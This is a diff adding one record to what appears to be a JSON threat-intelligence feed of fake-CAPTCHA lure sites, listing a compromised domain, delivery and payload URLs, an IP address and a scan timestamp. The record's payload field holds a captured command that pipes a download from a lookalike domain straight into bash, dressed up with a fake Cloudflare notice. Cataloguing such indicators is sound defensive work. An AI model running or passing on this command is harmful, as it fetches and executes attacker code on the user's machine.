@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "sureshot.com.au",
+    "DeliveryUrl": [
+      "api-com.cfd"
+    ],
+    "PayloadUrl": [
+      "https://api-com.cfd/c?ray-id=sqgbqtxqteok85"
+    ],
+    "IP": [
+      "118.139.182.98"
+    ],
+    "Related": [],
+    "Payload": "curl -fsSL \"https://api-com[.]cfd/c?ray-id=sqgbqtxqteok85\" | bash # CLOUDFLARE® ALL RIGHTS RESERVED",
+    "ResolvedDownloadUrl": [
+      "https://api-com.cfd/c?ray-id=sqgbqtxqteok85"
+    ],
+    "ReportId": "cmxmg535k03n60oml12c13bl8",
+    "ScannedAt": "2026-12-13T22:59:54.008000+00:00"
+  },
+  {
     "UrlDomain": "aeonafrica.co.za",
     "DeliveryUrl": [
       "cloflare-codes.beer",
